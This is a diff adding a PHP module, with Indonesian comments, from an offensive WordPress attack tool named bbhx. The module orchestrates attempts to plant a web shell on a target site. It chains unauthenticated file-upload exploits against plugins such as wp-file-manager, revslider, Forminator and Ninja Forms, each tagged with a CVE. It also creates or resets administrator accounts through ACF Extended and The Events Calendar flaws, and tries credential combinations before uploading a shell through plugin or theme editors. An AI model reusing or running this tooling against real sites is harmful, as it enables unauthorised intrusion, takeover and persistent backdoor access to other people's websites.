@@ -1,0 +1,150 @@
+<?php
+/**
+ * bbhx — acquire
+ * orchestrator acquire_shell (urutan strategi unauth -> admin -> login)
+ *
+ * Pecahan dari bbhx.php (monolith). Di-require oleh bbhx.php.
+ */
+
+// ------------------------------------------------------------------ acquire shell (orchestrator)
+function acquire_shell(Http $h, array $opts, array $recon = []) {
+    $shellName = $opts['shell'] ?: 'bbhx.php';
+    $uploadsUrl = $recon['uploads']['url'] ?? $h->u('/wp-content/uploads/');
+
+    // 0) cache / shell lama masih hidup?
+    $st = load_state($h->base);
+    if (!empty($st['shell']['url']) && verify_shell($h, $st['shell']['url'])) {
+        ok('shell cache masih hidup: ' . $st['shell']['url']);
+        return $st['shell'];
+    }
+
+    // 1) wp-file-manager (jalur unauth) — cek juga via file utama kalau readme.txt gak ada
+    $wfm = wfm_check($h, $recon['plugins'] ?? []);
+    if (!empty($wfm['plugin'])) {
+        info('wp-file-manager terdeteksi' . (!empty($wfm['version']) ? ' v' . $wfm['version'] : '') . ' -> coba jalur elFinder (unauth)...');
+        $url = try_elfinder($h, $uploadsUrl, $shellName);
+        if ($url && verify_shell($h, $url)) {
+            $shell = ['url' => $url, 'type' => 'elfinder (wp-file-manager)', 'user' => null];
+            save_state($h->base, ['shell' => $shell]);
+            return $shell;
+        }
+        warn('jalur wp-file-manager gagal / connector terkunci');
+    }
+
+    // 1b) plugin unauth lain di vuln_db (semua tanpa kredensial)
+    $unauth = [
+        ['slug' => 'simple-file-list', 'type' => 'simple-file-list (png -> php rename)',
+         'fn' => function () use ($h) { return try_simplefilelist($h); },
+         'hint' => 'butuh plugin aktif + folder wp-content/uploads/simple-file-list'],
+        ['slug' => 'revslider', 'type' => 'revslider (update_plugin zip)',
+         'fn' => function () use ($h, $shellName) { return try_revslider($h, $shellName); },
+         'hint' => 'butuh plugin aktif + admin-ajax terbuka'],
+        ['slug' => 'wp-symposium', 'type' => 'wp-symposium (UploadHandler)',
+         'fn' => function () use ($h, $shellName) { return try_wpsymposium($h, $shellName); },
+         'hint' => 'butuh endpoint server/php/index.php'],
+        ['slug' => 'pro-elements', 'type' => 'pro-elements (CVE-2026-32475 form upload)',
+         'fn' => function () use ($h, $shellName, $opts, $recon) {
+             $v = $recon['plugins']['pro-elements']['version'] ?? null;
+             return try_proelements($h, $shellName, $opts, $v !== null && version_compare($v, '4.2.1', '>'));
+         },
+         'hint' => 'butuh halaman published + Form widget + field File Upload non-required (versi <= 4.2.1)'],
+        ['slug' => 'elementor-pro', 'type' => 'elementor-pro (CVE-2026-32475 form upload)',
+         'fn' => function () use ($h, $shellName, $opts, $recon) {
+             $v = $recon['plugins']['elementor-pro']['version'] ?? null;
+             return try_proelements($h, $shellName, $opts, $v !== null && version_compare($v, '4.2.1', '>'));
+         },
+         'hint' => 'butuh halaman published + Form widget + field File Upload non-required (versi <= 4.2.1)'],
+        ['slug' => 'forminator', 'type' => 'forminator (CVE-2026-15748 forged upload)',
+         'fn' => function () use ($h, $shellName, $recon) {
+             $v = $recon['plugins']['forminator']['version'] ?? null;
+             return try_forminator($h, $shellName, $v !== null && version_compare($v, '1.56.1', '>'));
+         },
+         'hint' => 'butuh halaman form custom Forminator punya field Upload + Select (versi <= 1.56.1)'],
+        ['slug' => 'ninja-forms-uploads', 'type' => 'ninja-forms-uploads (CVE-2026-0740 temp-name traversal)',
+         'fn' => function () use ($h, $shellName, $recon) {
+             $v = $recon['plugins']['ninja-forms-uploads']['version'] ?? null;
+             return try_ninjaforms($h, $shellName, $v !== null && version_compare($v, '3.3.26', '>'), $v);
+         },
+         'hint' => 'butuh Ninja Forms + File Uploads aktif (versi <= 3.3.26)'],
+    ];
+    foreach ($unauth as $m) {
+        if (!isset($recon['plugins'][$m['slug']])) continue;
+        $ver = !empty($recon['plugins'][$m['slug']]['version']) ? ' v' . $recon['plugins'][$m['slug']]['version'] : '';
+        info($m['slug'] . $ver . ' terdeteksi -> coba ' . $m['type'] . ' (unauth)...');
+        $url = $m['fn']();
+        if ($url && verify_shell($h, $url)) {
+            $shell = ['url' => $url, 'type' => $m['type'], 'user' => null];
+            save_state($h->base, ['shell' => $shell]);
+            return $shell;
+        }
+        warn('jalur ' . $m['slug'] . ' gagal (' . $m['hint'] . ')');
+    }
+
+    // 1c) ACF Extended (CVE-2025-13486): form[render] callable -> wp_insert_user = bikin admin baru tanpa login
+    $acfeCreds = null;
+    if (isset($recon['plugins']['acf-extended'])) {
+        $ver = $recon['plugins']['acf-extended']['version'] ?? null;
+        info('acf-extended' . ($ver ? ' v' . $ver : '') . ' terdeteksi -> coba bikin admin unauth (CVE-2025-13486)...');
+        if (!try_acfextended($h, $acfeCreds, $ver !== null && version_compare($ver, '0.9.1.1', '>'), $ver)) {
+            warn('jalur acf-extended gagal (butuh halaman berisi form ACF Extended yg bocorin nonce; versi <= 0.9.1.1)');
+        }
+    }
+
+    // 1d) The Events Calendar (CVE-2026-78006/78159): komentar event -> gadget/callable -> wp_update_user = reset password admin
+    $tecCreds = null;
+    if (isset($recon['plugins']['the-events-calendar'])) {
+        $ver = $recon['plugins']['the-events-calendar']['version'] ?? null;
+        info('the-events-calendar' . ($ver ? ' v' . $ver : '') . ' terdeteksi -> coba reset admin unauth via komentar event...');
+        $tecUsers = array_keys($recon['users'] ?? []);
+        if (!try_tec($h, $tecCreds, $ver !== null && version_compare($ver, '6.17.3', '>'), $ver, $tecUsers)) {
+            warn('jalur the-events-calendar gagal (butuh halaman event + komentar aktif + V2 template; versi <= 6.17.3)');
+        }
+    }
+
+    // 2) dengan kredensial (bawaan -U/-P + akun admin hasil acf-extended / tec kalau ada)
+    $users = $opts['users'] ?: [];
+    $passes = $opts['pass'] ?: [];
+    $combos = [];
+    if ($acfeCreds) $combos[] = [$acfeCreds['user'], $acfeCreds['pass']];
+    if ($tecCreds) $combos[] = [$tecCreds['user'], $tecCreds['pass']];
+    if ($users && $passes) {
+        foreach ($users as $u) foreach ($passes as $p) $combos[] = [$u, $p];
+    }
+    if ($combos) {
+        info('coba login + pasang shell (' . count($combos) . ' kombinasi)...');
+        $themes = [];
+        if (!empty($recon['themes'])) $themes = array_keys($recon['themes']);
+        foreach ($combos as $c) {
+            list($u, $p) = $c;
+            if (!wp_login($h, $u, $p)) { dbg("login gagal: $u/$p"); continue; }
+            ok('login OK: ' . $u);
+            $src = '';
+            if ($acfeCreds && $u === $acfeCreds['user']) $src = ' [admin baru via acf-extended]';
+            if ($tecCreds && $u === $tecCreds['user']) $src = ' [admin di-reset via the-events-calendar]';
+            $attempts = [
+                ['REST media upload', function () use ($h, $shellName) { return try_rest_media($h, $shellName); }],
+                ['plugin zip upload', function () use ($h) { return try_plugin_upload($h); }],
+                ['theme editor',      function () use ($h, $themes) { return try_theme_editor($h, $themes); }],
+                ['plugin editor',     function () use ($h) { return try_plugin_editor($h); }],
+            ];
+            foreach ($attempts as $i => $a) {
+                list($label, $fn) = $a;
+                info("strategi: $label");
+                $url = $fn();
+                if ($url && verify_shell($h, $url)) {
+                    $shell = ['url' => $url, 'type' => $label . $src, 'user' => $u];
+                    save_state($h->base, ['shell' => $shell]);
+                    return $shell;
+                }
+                dbg("$label: " . var_export($url, true) . ' (verif gagal)');
+            }
+            warn("login $u OK tapi semua strategi upload/editor gagal");
+        }
+    } else {
+        warn('tidak ada kredensial (-U/-P) dan jalur unauth juga gagal');
+        dim('contoh: php bbhx.php -u ' . $h->base . ' shell -U admin -P <password>');
+    }
+    return null;
+}
+
+
